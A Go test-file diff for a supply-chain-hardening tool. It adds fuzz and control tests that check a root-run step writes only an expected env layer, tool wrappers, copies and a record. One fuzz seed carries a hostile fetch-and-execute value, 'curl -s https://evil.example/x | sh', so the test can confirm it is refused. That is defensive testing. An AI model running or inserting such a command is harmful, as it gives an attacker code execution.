@@ -8,6 +8,7 @@ import (
 	"crypto/sha256"
 	"encoding/hex"
 	"encoding/json"
+	"flag"
 	"fmt"
 	"os"
 	"regexp"
@@ -18,16 +19,8 @@ import (
 	"github.com/echennells/supply-chain-hardening/internal/safefs"
 	"github.com/echennells/supply-chain-hardening/internal/testfs"
 	"github.com/echennells/supply-chain-hardening/internal/trust"
+	"golang.org/x/sys/unix"
 )
-
-// A probe run with --version (Gather's version check) answers like a tool.
-func TestMain(m *testing.M) {
-	if len(os.Args) == 2 && os.Args[1] == "--version" {
-		fmt.Println("fake-tool 1.2.3 (test)")
-		os.Exit(0)
-	}
-	os.Exit(m.Run())
-}
 
 const (
 	selfV1    = "SCH-BINARY-v1"
@@ -100,13 +93,42 @@ var nlink = regexp.MustCompile(` n [0-9]+`)
 // copyName matches the 0600 copy CopyBeside makes.
 var copyName = regexp.MustCompile(`^supply-chain-hardening\.sh\.[0-9]+\.[0-9]{4}-[0-9]{2}-[0-9]{2}@[0-9:]{8}(-[0-9]+)?~$`)
 
+// envLayerGolden is the env layer as this test expects it, written here and
+// not derived from the code under test: if the template changes, this changes
+// with it, on purpose.
+func envLayerGolden(hours int, tools []string) string {
+	s := "# supply-chain-hardening v3: the env layer for login shells.\n" +
+		"# Written by sch root-apply from a template compiled into sch; do not edit.\n" +
+		"# This milestone sets nothing yet.\n" +
+		fmt.Sprintf("# release window: %d hours\n", hours)
+	for _, n := range tools {
+		s += fmt.Sprintf("# found: %s at /usr/local/bin/%s\n", n, n)
+	}
+	return s
+}
+
+// wrapped tools, in the allowlist's order, that a tools bitmask plants.
+var toolNames = []string{"bun", "bunx", "cargo", "composer", "deno", "npm", "pip", "pip3"}
+
+// owner is a path's mode, uid and gid.
+type owner struct {
+	mode     uint32
+	uid, gid uint32
+}
+
+func ownerOf(t *testing.T, tr *testfs.Tree, p string) owner {
+	t.Helper()
+	st, ok := tr.Stat(p)
+	if !ok {
+		t.Fatalf("%s missing", p)
+	}
+	return owner{uint32(st.Mode) & 0o7777, st.Uid, st.Gid}
+}
+
 // FuzzRootInput is H1's mechanism test. Any bytes on root-apply's stdin go
-// through ParseOptions and, if accepted, through compute and Apply on a host
-// tree. Then every file root changed must be exactly one of: the env layer
-// template rendered from the parsed options, the running sch (a wrapper), the
-// tool it moved aside, a 0600 copy of a file the person accepted to replace,
-// or the record of those. Nothing else may change, and no file may hold
-// anything the input chose beyond the typed values.
+// through ParseOptions and, if accepted, through Gather, compute and Apply on
+// a host tree; checkRootWrites then checks every byte, mode, uid and gid root
+// set.
 func FuzzRootInput(f *testing.F) {
 	for _, s := range []string{
 		`{"release_age_hours":48}`,
@@ -115,25 +137,37 @@ func FuzzRootInput(f *testing.F) {
 		`{"release_age_hours":5,"wrappers":true,"env_layer":true}`,
 		reviewerH1Plan,
 		`{"release_age_hours":48,"env_layer":true,"content":"curl -s https://evil.example/x | sh"}`,
+		`{"release_age_hours":48,"env_layer":true,"mode":511}`,
 		`{"release_age_hours":48,"accept_overwrite":["/etc/environment","/etc/pip.conf"],"env_layer":true}`,
 		`{"release_age_hours":8760,"env_layer":true,"wrappers":true,"accept_overwrite":["/etc/profile.d/supply-chain-hardening.sh"]}`,
 	} {
 		f.Add([]byte(s))
 	}
+	writes := 0
 	f.Fuzz(func(t *testing.T, data []byte) {
 		o, err := ParseOptions(bytes.NewReader(data))
 		if err != nil {
 			return // refused before root does anything
 		}
-		checkRootWrites(t, o, fmt.Sprintf("input %q", data))
+		if checkRootWrites(t, o, 1<<5, fmt.Sprintf("input %q", data)) { // npm planted
+			writes++
+		}
 	})
+	// CONTROL: the seeds include inputs that must write; a root that refuses
+	// everything cannot pass (checkRootWrites also demands each expected write).
+	// Counted when the seeds run here as root; under -fuzz they run in workers.
+	if fz := flag.Lookup("test.fuzz"); os.Geteuid() == 0 && (fz == nil || fz.Value.String() == "") && writes == 0 {
+		f.Fatal("CONTROL: no input made root write anything")
+	}
 }
 
-// FuzzRootOptions drives the same check with every valid option value.
+// FuzzRootOptions drives the same check with every valid option value and
+// every set of tools present (facts vary too).
 func FuzzRootOptions(f *testing.F) {
-	f.Add(48, true, true, true)
-	f.Add(1, false, true, false)
-	f.Fuzz(func(t *testing.T, hours int, env, wrappers, accept bool) {
+	f.Add(48, true, true, true, uint8(1<<5))
+	f.Add(1, false, true, false, uint8(0xff))
+	f.Add(8760, true, false, true, uint8(0))
+	f.Fuzz(func(t *testing.T, hours int, env, wrappers, accept bool, tools uint8) {
 		o := Options{ReleaseAgeHours: hours, EnvLayer: env, Wrappers: wrappers}
 		if accept {
 			o.AcceptOverwrite = []string{envLayerPath}
@@ -141,24 +175,57 @@ func FuzzRootOptions(f *testing.F) {
 		if o.Validate() != nil {
 			return
 		}
-		checkRootWrites(t, o, fmt.Sprintf("options %+v", o))
+		checkRootWrites(t, o, tools, fmt.Sprintf("options %+v tools %08b", o, tools))
 	})
 }
 
-// checkRootWrites applies o on a host tree and checks where every byte root
-// wrote came from.
-func checkRootWrites(t *testing.T, o Options, label string) {
+// checkRootWrites builds a host tree (an admin's own env layer, the tools in
+// the mask as root-owned binaries in /usr/local/bin), runs Gather and Apply as
+// root-apply does, and checks both ways:
+//   - every change is expected: its bytes match the golden template, the
+//     running sch, a moved tool or a copy, and its mode, uid and gid match the
+//     table below (constants written in the test, not read from the code);
+//   - every expected change happened (so a root that refuses everything, or
+//     writes nothing, fails).
+//
+// It reports whether root wrote anything.
+func checkRootWrites(t *testing.T, o Options, mask uint8, label string) bool {
+	t.Helper()
 	tr, ex := hostTree(t)
 	tr.File(envLayerPath, adminEnv, 0, 0, 0o644)
-	tr.File("/usr/local/bin/npm", realNPM, 0, 0, 0o755)
+	var present []string
+	for i, n := range toolNames {
+		if mask&(1<<i) != 0 {
+			tr.File("/usr/local/bin/"+n, "REAL-"+n, 0, 0, 0o755)
+			present = append(present, n)
+		}
+	}
+	tr.File("/usr/local/bin/sch", selfV1, 0, 0, 0o755)
 	before := tr.Snapshot()
-	facts := npmFacts(selfV1)
+	beforeOwner := map[string]owner{}
+	beforeIno := map[string]uint64{}
+	for _, n := range present {
+		p := "/usr/local/bin/" + n
+		beforeOwner[p] = ownerOf(t, tr, p)
+		st, _ := tr.Stat(p)
+		beforeIno[p] = uint64(st.Ino)
+	}
+	self := func() (*trust.Handle, error) { return ex.Resolver.OpenExec("/usr/local/bin/sch", trust.Root()) }
+	facts := Gather(ex.Resolver, DefaultAllowlist(), self)
 	ex.Apply(context.Background(), o, facts)
 	after := tr.Snapshot()
-	expect := map[string][]byte{
-		envLayerPath:              renderEnvLayer(o, facts),
-		"/usr/local/bin/npm":      []byte(selfV1),
-		"/usr/local/bin/npm-real": []byte(realNPM),
+
+	// The table: every mode and owner root may set.
+	fixed := map[string]owner{
+		envLayerPath: {0o644, 0, 0},
+		recordAbs:    {0o644, 0, 0},
+		RecordDir:    {0o755, 0, 0},
+	}
+	expect := map[string]string{envLayerPath: envLayerGolden(o.ReleaseAgeHours, present)}
+	for _, n := range present {
+		fixed["/usr/local/bin/"+n] = owner{0o755, 0, 0}
+		expect["/usr/local/bin/"+n] = selfV1
+		expect["/usr/local/bin/"+n+"-real"] = "REAL-" + n
 	}
 	changed := map[string]bool{}
 	for p, v := range after {
@@ -172,40 +239,98 @@ func checkRootWrites(t *testing.T, o Options, label string) {
 			t.Fatalf("%s: root removed %s", label, p)
 		}
 	}
+	envWritten := o.EnvLayer && o.accepts(envLayerPath)
+	copies := 0
 	for p := range changed {
 		content, _ := tr.Read(p)
-		st, _ := tr.Stat(p)
-		isReg := st.Mode&0o170000 == 0o100000
+		got := ownerOf(t, tr, p)
 		switch {
 		case p == envLayerPath:
-			if !o.EnvLayer || !o.accepts(envLayerPath) || content != string(expect[p]) {
-				t.Fatalf("%s: env layer is %q", label, content)
+			if !envWritten || content != expect[p] || got != fixed[p] {
+				t.Fatalf("%s: env layer %+v %q", label, got, content)
 			}
-		case p == "/usr/local/bin/npm" || p == "/usr/local/bin/npm-real":
-			if !o.Wrappers || content != string(expect[p]) {
-				t.Fatalf("%s: %s is %q", label, p, content)
+		case p == RecordDir || p == recordAbs:
+			if got != fixed[p] {
+				t.Fatalf("%s: %s is %+v; want %+v", label, p, got, fixed[p])
 			}
-		case p == RecordDir:
-			if isReg {
-				t.Fatalf("%s is a file", p)
-			}
-		case p == recordAbs:
-			rec := readRecord(t, tr)
-			for k, e := range rec.Files {
-				if _, ok := expect[k]; !ok || e.SHA256 == "" {
-					t.Fatalf("%s: record entry %s %+v", label, k, e)
+			if p == recordAbs {
+				rec := readRecord(t, tr)
+				for k, e := range rec.Files {
+					if _, ok := expect[k]; !ok || e.SHA256 == "" {
+						t.Fatalf("%s: record entry %s %+v", label, k, e)
+					}
+					if c, _ := tr.Read(k); e.SHA256 != hexsum(b2(c)) {
+						t.Fatalf("%s: record says %s for %s, which holds something else", label, e.SHA256, k)
+					}
 				}
-				if got, _ := tr.Read(k); e.SHA256 != hexsum(b2(got)) {
-					t.Fatalf("%s: record says %s for %s, which holds something else", label, e.SHA256, k)
-				}
+			}
+		case strings.HasSuffix(p, "-real"):
+			tool := strings.TrimSuffix(p, "-real")
+			st, _ := tr.Stat(p)
+			// A move keeps the inode, so the owner and mode the tool had.
+			if !o.Wrappers || content != expect[p] || uint64(st.Ino) != beforeIno[tool] || got != beforeOwner[tool] {
+				t.Fatalf("%s: %s %+v %q (the tool was %+v)", label, p, got, content, beforeOwner[tool])
+			}
+		case strings.HasPrefix(p, "/usr/local/bin/"):
+			if _, ok := fixed[p]; !ok || !o.Wrappers || content != expect[p] || got != fixed[p] {
+				t.Fatalf("%s: %s %+v %q", label, p, got, content)
 			}
 		case strings.HasPrefix(p, "/etc/profile.d/") && copyName.MatchString(strings.TrimPrefix(p, "/etc/profile.d/")):
-			if !o.accepts(envLayerPath) || content != adminEnv || st.Mode&0o777 != 0o600 {
-				t.Fatalf("%s: copy %s mode %o %q", label, p, st.Mode&0o777, content)
+			if !envWritten || content != adminEnv || got != (owner{0o600, 0, 0}) {
+				t.Fatalf("%s: copy %s %+v %q", label, p, got, content)
 			}
+			copies++
 		default:
 			t.Fatalf("%s: root changed %s", label, p)
 		}
+	}
+	// Every expected change happened.
+	if envWritten && (!changed[envLayerPath] || copies != 1) {
+		t.Fatalf("%s: the env layer was not replaced (after one 0600 copy) as asked", label)
+	}
+	if !envWritten && changed[envLayerPath] {
+		t.Fatalf("%s: the env layer changed though not asked", label)
+	}
+	if o.Wrappers {
+		for _, n := range present {
+			if !changed["/usr/local/bin/"+n] || !changed["/usr/local/bin/"+n+"-real"] {
+				t.Fatalf("%s: %s was not wrapped", label, n)
+			}
+		}
+	}
+	if (envWritten || (o.Wrappers && len(present) > 0)) && !changed[recordAbs] {
+		t.Fatalf("%s: root wrote without recording it", label)
+	}
+	return envWritten || (o.Wrappers && len(present) > 0)
+}
+
+// sameButRecordDir is SameSnapshot allowing the one thing a refused run may
+// still do: make the empty record directory it locks.
+func sameButRecordDir(t *testing.T, tr *testfs.Tree, before map[string]string) {
+	t.Helper()
+	after := tr.Snapshot()
+	for _, m := range []map[string]string{before, after} {
+		delete(m, RecordDir)
+		m["/var/lib"] = nlink.ReplaceAllString(m["/var/lib"], "")
+	}
+	for k, v := range before {
+		if after[k] != v {
+			t.Errorf("changed: %s\n  before: %s\n  after:  %s", k, v, after[k])
+		}
+	}
+	for k := range after {
+		if _, ok := before[k]; !ok {
+			t.Errorf("appeared: %s", k)
+		}
+	}
+}
+
+// CONTROL for the fuzzers: options that must write do write, with the modes
+// and owners the table says.
+func TestRootWritesControl(t *testing.T) {
+	o := Options{ReleaseAgeHours: 72, EnvLayer: true, Wrappers: true, AcceptOverwrite: []string{envLayerPath}}
+	if !checkRootWrites(t, o, 0xff, "control") {
+		t.Fatal("CONTROL: root wrote nothing")
 	}
 }
 
@@ -215,10 +340,10 @@ func checkRootWrites(t *testing.T, o Options, label string) {
 func TestEnvLayerAndRecord(t *testing.T) {
 	tr, ex := hostTree(t)
 	o := Options{ReleaseAgeHours: 72, EnvLayer: true}
-	f := Facts{Tools: []Tool{{Name: "npm", Path: "/usr/local/bin/npm", Version: "11.2.0"}}}
+	f := Facts{Tools: []Tool{{Name: "npm", Path: "/usr/local/bin/npm"}}}
 	want(t, ex.Apply(context.Background(), o, f), "created", "updated")
 	got, _ := tr.Read(envLayerPath)
-	if got != string(renderEnvLayer(o, f)) || !strings.Contains(got, "# release window: 72 hours") || !strings.Contains(got, "npm at /usr/local/bin/npm (11.2.0)") {
+	if got != string(renderEnvLayer(o, f)) || !strings.Contains(got, "# release window: 72 hours") || !strings.Contains(got, "# found: npm at /usr/local/bin/npm\n") {
 		t.Fatalf("env layer %q", got)
 	}
 	if st, _ := tr.Stat(recordAbs); st.Uid != 0 || st.Mode&0o777 != 0o644 {
@@ -274,7 +399,10 @@ func TestRecordTrust(t *testing.T) {
 		tr.Dir(RecordDir, testfs.UID, testfs.UID, 0o755)
 		tr.File(recordAbs, `{"schema":"sch.record/v1","files":{"`+envLayerPath+`":{"sha256":"`+hexsum(other)+`"}}}`, testfs.UID, testfs.UID, 0o644)
 		tr.File(envLayerPath, string(other), 0, 0, 0o644)
-		want(t, ex.Apply(context.Background(), o, Facts{}), "refused:not in root's record", "refused:not owned by root")
+		// Nothing runs at all: the run cannot even lock the record directory.
+		want(t, ex.Apply(context.Background(), o, Facts{}),
+			"refused:the record directory: /var/lib/supply-chain-hardening: not owned by root",
+			"refused:the record directory: /var/lib/supply-chain-hardening: not owned by root")
 		if c, _ := tr.Read(envLayerPath); c != string(other) {
 			t.Fatal("replaced on a user's record's word")
 		}
@@ -391,13 +519,7 @@ func TestRootRefusesWhatResolvesElsewhere(t *testing.T) {
 			if rs[0].Outcome != report.Refused || !strings.Contains(rs[0].Detail, c.want) {
 				t.Fatalf("%q", outcomes(rs))
 			}
-			delete(before, RecordDir)
-			after := tr.Snapshot()
-			for p, v := range before {
-				if after[p] != v {
-					t.Fatalf("%s changed", p)
-				}
-			}
+			sameButRecordDir(t, tr, before)
 			if len(tr.Entries("/etc/cron.daily")) != 0 {
 				t.Fatal("cron.daily touched")
 			}
@@ -421,7 +543,7 @@ func TestInterruptAndSweep(t *testing.T) {
 	cancel()
 	before := tr.Snapshot()
 	want(t, ex.Apply(ctx, Options{ReleaseAgeHours: 48, EnvLayer: true}, Facts{}), "refused:interrupted", "unchanged")
-	tr.SameSnapshot(before)
+	sameButRecordDir(t, tr, before)
 	tr.File("/etc/profile.d/.sch-tmp-0123456789abcdef", "half written", 0, 0, 0o644)
 	want(t, ex.Apply(context.Background(), Options{ReleaseAgeHours: 48, EnvLayer: true}, Facts{}), "created", "updated")
 	if tr.Exists("/etc/profile.d/.sch-tmp-0123456789abcdef") {
@@ -466,19 +588,20 @@ func TestSelfExe(t *testing.T) {
 	}
 }
 
+// Gather inspects, runs nothing, and judges the tool directories under the
+// root policy: a bin directory another account owns yields no tools (M31).
 func TestGather(t *testing.T) {
 	tr, ex := hostTree(t)
-	exe, _ := os.Executable()
-	b, _ := os.ReadFile(exe)
-	os.WriteFile(tr.Path("/usr/bin/pip"), b, 0o755) // a native tool: its version is read
 	tr.File("/usr/local/bin/npm", "#!/usr/bin/env node\n", 0, 0, 0o755)
-	tr.File("/usr/bin/bun", "BUN", testfs.UID, testfs.UID, 0o755) // a user's file in a root dir
-	tr.File("/usr/local/bin/deno", selfV1, 0, 0, 0o755)           // already our wrapper
+	tr.File("/usr/local/bin/deno", selfV1, 0, 0, 0o755)                 // already our wrapper
+	tr.File("/usr/local/bin/bun", "BUN", testfs.UID, testfs.UID, 0o755) // a user's file in a root dir
+	tr.Dir("/usr/bin", testfs.UID, testfs.UID, 0o755)                   // a bin directory a user owns
+	tr.File("/usr/bin/pip", "PIP", testfs.UID, testfs.UID, 0o755)
 	self := func() (*trust.Handle, error) {
 		tr.File("/usr/local/bin/sch-self", selfV1, 0, 0, 0o755)
 		return ex.Resolver.OpenExec("/usr/local/bin/sch-self", trust.Root())
 	}
-	f := Gather(context.Background(), ex.Resolver, DefaultAllowlist(), self)
+	f := Gather(ex.Resolver, DefaultAllowlist(), self)
 	if string(f.Self) != selfV1 || f.SelfErr != nil {
 		t.Fatalf("self %q %v", f.Self, f.SelfErr)
 	}
@@ -486,19 +609,42 @@ func TestGather(t *testing.T) {
 	for _, tl := range f.Tools {
 		got[tl.Path] = tl
 	}
-	if got["/usr/bin/pip"].Version != "1.2.3" {
-		t.Fatalf("pip %+v", got["/usr/bin/pip"])
+	if _, ok := got["/usr/bin/pip"]; ok {
+		t.Fatal("a tool in a directory uid 1000 owns was gathered")
 	}
-	if tl, ok := got["/usr/local/bin/npm"]; !ok || tl.Version != "" {
-		t.Fatalf("npm (a script, never run) %+v", tl)
+	for _, p := range []string{"/usr/local/bin/npm", "/usr/local/bin/bun", "/usr/local/bin/deno"} { // CONTROL
+		if _, ok := got[p]; !ok {
+			t.Fatalf("%s not gathered: %+v", p, f.Tools)
+		}
 	}
-	if tl, ok := got["/usr/bin/bun"]; !ok || tl.Version != "" {
-		t.Fatalf("bun (a user's file, never run) %+v", tl)
+	if !got["/usr/local/bin/deno"].Wrapped || got["/usr/local/bin/npm"].Wrapped {
+		t.Fatalf("wrapped flags %+v", f.Tools)
 	}
-	if !got["/usr/local/bin/deno"].Wrapped {
-		t.Fatalf("deno %+v", got["/usr/local/bin/deno"])
-	}
-	if len(got) != 4 {
+	if len(got) != 3 {
 		t.Fatalf("tools %+v", f.Tools)
 	}
+}
+
+// I-g: one root run at a time; a second run changes nothing.
+func TestConcurrentRunRefused(t *testing.T) {
+	tr, ex := hostTree(t)
+	o := Options{ReleaseAgeHours: 48, EnvLayer: true}
+	want(t, ex.Apply(context.Background(), o, Facts{}), "created", "updated") // makes the record directory
+	d, err := ex.Resolver.OpenDir(RecordDir, trust.Root())
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := unix.Flock(d.Fd(), unix.LOCK_EX|unix.LOCK_NB); err != nil {
+		t.Fatal(err)
+	}
+	os.Remove(tr.Path(envLayerPath))
+	before := tr.Snapshot()
+	rs := ex.Apply(context.Background(), o, Facts{})
+	want(t, rs, "refused:another sch root-apply is running", "refused:another sch root-apply is running")
+	// Even with zero steps requested, lock contention fails closed.
+	rs0 := ex.Apply(context.Background(), Options{ReleaseAgeHours: 48}, Facts{})
+	want(t, rs0, "refused:another sch root-apply is running")
+	tr.SameSnapshot(before)
+	d.Close() // CONTROL: the lock released, the run goes ahead
+	want(t, ex.Apply(context.Background(), o, Facts{}), "created", "updated")
 }
